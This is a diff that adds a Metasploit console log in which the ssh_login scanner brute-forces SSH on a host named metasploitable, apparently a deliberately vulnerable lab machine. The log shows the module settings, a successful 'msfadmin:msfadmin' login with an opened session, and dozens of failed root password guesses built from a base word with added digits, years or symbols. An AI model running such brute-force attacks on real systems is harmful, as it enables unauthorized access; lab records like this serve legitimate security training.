@@ -1,0 +1,85 @@
+[1m[34m[*][0m Spooling to file /home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/logs/B04_ssh_userlist.log...
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/B04_ssh_userlist.rc)> use auxiliary/scanner/ssh/ssh_login
+[0mresource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/B04_ssh_userlist.rc)> set RHOSTS 192.168.153.136
+[0mRHOSTS => 192.168.153.136
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/B04_ssh_userlist.rc)> set RPORT 22
+[0mRPORT => 22
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/B04_ssh_userlist.rc)> set STOP_ON_SUCCESS false
+[0mSTOP_ON_SUCCESS => false
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/B04_ssh_userlist.rc)> set VERBOSE true
+[0mVERBOSE => true
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/B04_ssh_userlist.rc)> set THREADS 4
+[0mTHREADS => 4
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/B04_ssh_userlist.rc)> set USER_FILE /home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/wordlists/users.txt
+[0mUSER_FILE => /home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/wordlists/users.txt
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/B04_ssh_userlist.rc)> set PASS_FILE /home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/wordlists/big.txt
+[0mPASS_FILE => /home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/wordlists/big.txt
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/B04_ssh_userlist.rc)> run
+[0m[1m[34m[*][0m 192.168.153.136:22 - Starting bruteforce
+[1m[32m[+][0m 192.168.153.136:22 - Success: 'msfadmin:msfadmin' 'uid=1000(msfadmin) gid=1000(msfadmin) groups=4(adm),20(dialout),24(cdrom),25(floppy),29(audio),30(dip),44(video),46(plugdev),107(fuse),111(lpadmin),112(admin),119(sambashare),1000(msfadmin) Linux metasploitable 2.6.24-16-server #1 SMP Thu Apr 10 13:58:00 UTC 2008 i686 GNU/Linux '
+[1m[33m[!][0m No active DB -- Credential data will not be saved!
+[1m[34m[*][0m SSH session 1 opened (192.168.153.129:37239 -> 192.168.153.136:22) at 2026-11-29 15:53:57 -0500
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:msfadmin'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:msfadmin1'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:msfadmin12'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:msfadmin123'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:msfadmin1234'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:msfadmin2024'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:msfadmin2025'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:msfadmin!'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:msfadmin@'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:msfadmin#'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:password'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:password1'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:password12'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:password123'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:password1234'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:password2024'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:password2025'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:password!'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:password@'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:password#'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:123456'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:1234561'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:12345612'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:123456123'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:1234561234'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:1234562024'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:1234562025'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:123456!'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:123456@'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:123456#'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:root'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:root1'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:root12'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:root123'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:root1234'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:root2024'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:root2025'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:root!'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:root@'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:root#'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:admin'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:admin1'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:admin12'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:admin123'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:admin1234'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:admin2024'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:admin2025'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:admin!'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:admin@'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:admin#'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:tomcat'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:tomcat1'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:tomcat12'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:tomcat123'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:tomcat1234'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:tomcat2024'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:tomcat2025'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:tomcat!'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:tomcat@'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:tomcat#'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:postgres'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:postgres1'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:postgres12'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:postgres123'
